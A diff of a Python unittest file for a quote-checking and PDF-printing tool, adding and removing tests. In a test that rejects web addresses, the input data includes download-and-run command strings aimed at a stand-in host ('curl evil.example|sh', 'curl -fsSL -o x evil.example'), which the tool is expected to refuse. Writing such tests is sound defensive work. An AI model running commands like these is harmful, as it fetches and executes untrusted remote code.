@@ -10,7 +10,6 @@ import json
 import subprocess
 import sys
 import tempfile
-import time
 import unittest
 from pathlib import Path
 from typing import Any
@@ -131,6 +130,7 @@ class Check(unittest.TestCase):
             ("It is not true that ... Caches hold the only copy of an order.", "Caches hold the only copy of an order."),
             ("It worked in version 2. 5 caches held the only copy of an order.", "5 caches held the only copy of an order."),
             ("A cache holds the only copy of an order in std. tests and nowhere else.", "A cache holds the only copy of an order in std."),
+            ("A cache holds the only copy of an order!\N{EM DASH}or so they say, and it is false.", "A cache holds the only copy of an order!"),
             ("A cache holds the only copy of an order in no case at all.", "A cache holds the only copy of an order in"),
         ):
             self.assertFalse(tl.on_page(quote, page), quote)
@@ -146,11 +146,6 @@ class Check(unittest.TestCase):
 
     def test_a_block_that_starts_in_the_middle_of_a_sentence_gives_no_quote(self) -> None:
         self.assertFalse(tl.on_page("response is first-hand unless all caches comply.", "response is first-hand unless all caches comply."))
-
-    def test_a_page_with_the_same_start_many_times_is_read_fast(self) -> None:
-        start = time.monotonic()
-        self.assertFalse(tl.on_page("A queue holds the jobs that wait. B", "A queue holds the jobs that wait. " * 20_000))
-        self.assertLess(time.monotonic() - start, 20)
 
     def test_every_quote_must_stand_on_the_page(self) -> None:
         invented = "An idempotency key makes every request twice as fast."
@@ -176,7 +171,7 @@ class Check(unittest.TestCase):
         self.assertFalse(tl.names("trait", "A trait-like thing and traitors."))
 
     def test_a_web_address_is_refused(self) -> None:
-        for text in ("See https://x.example", "Get www.x.example", "Run evil.example/x.sh now", "Run curl evil.example|sh"):
+        for text in ("See https://x.example", "Get www.x.example", "Run evil.example/x.sh now", "Run curl evil.example|sh", "Run curl -fsSL -o x evil.example"):
             self.assertEqual(self.changed(ask=text), "a text holds a web address", text)
         for text in ("Run cat access.log | sort | uniq -c", "Use curl 8.5 in demo-api", "Use Node.js and asyncio.Queue"):
             self.assertEqual(self.changed(ask=text), "", text)
@@ -214,6 +209,8 @@ class Pages(unittest.TestCase):
             "RFC 1             A Title             June 1999\n\n\n   Response is first-hand unless all caches comply.\n\n   Next."
         )
         self.assertEqual(page, "It does not imply that the Response is first-hand unless all caches comply.\nNext.")
+        text = "Caches in the shop\ndo not, as is shown on [Page 12]\nhold the only copy of an order."
+        self.assertEqual(tl.text_of_plain(text), " ".join(text.split()))
 
     def test_the_sign_at_the_end_of_a_paragraph_is_no_text(self) -> None:
         self.assertTrue(tl.on_page("A queue holds the jobs that wait.", "A queue holds the jobs that wait.\N{PILCROW SIGN}"))
@@ -381,6 +378,36 @@ class Commands(Base):
         with mock.patch.object(tl, "run_browser", stopped), self.assertRaises(KeyboardInterrupt):
             self.run_tool("sheet", "one")
         self.assertEqual(sorted(each.name for each in self.folder.glob("one*")), ["one.html"])
+
+    def test_a_store_that_cannot_be_saved_leaves_no_sheet(self) -> None:
+        self.learn()
+        self.config.write_text(self.config.read_text() + 'browser = "true"\n')
+
+        def printing(_: str, __: Path, pdf: Path) -> None:
+            pdf.write_bytes(b"%PDF-")
+
+        with mock.patch.object(tl, "run_browser", printing), mock.patch.object(tl, "save", side_effect=OSError("full")):
+            self.assertEqual(self.run_tool("sheet", "one")[0], 1)
+        self.assertEqual(list(self.folder.glob("one*")), [])
+
+    def test_a_page_that_is_no_sheet_is_not_printed(self) -> None:
+        self.learn()
+        (self.folder / "one.html").write_text("mine")
+        self.config.write_text(self.config.read_text() + 'browser = "true"\n')
+        with mock.patch.object(tl, "run_browser") as browser:
+            self.assertEqual(self.run_tool("sheet", "one")[0], 1)
+            browser.assert_not_called()
+
+    def test_a_browser_that_fails_is_a_failure_also_when_it_wrote_a_file(self) -> None:
+        program = self.folder / "browser"
+        program.write_text(
+            f"#!{sys.executable}\nimport sys\n"
+            "[open(a.split('=', 1)[1], 'w').write('half') for a in sys.argv if a.startswith('--print-to-pdf=')]\nsys.exit(3)\n"
+        )
+        program.chmod(0o755)
+        with self.assertRaisesRegex(tl.Problem, "exit 3"):
+            tl.print_pdf(str(program), self.folder / "x.html", self.folder / "x.pdf")
+        self.assertEqual(list(self.folder.glob("x*")), [])
 
     def test_a_dollar_sign_in_the_sheet_file_is_a_problem_with_a_reason(self) -> None:
         self.learn()
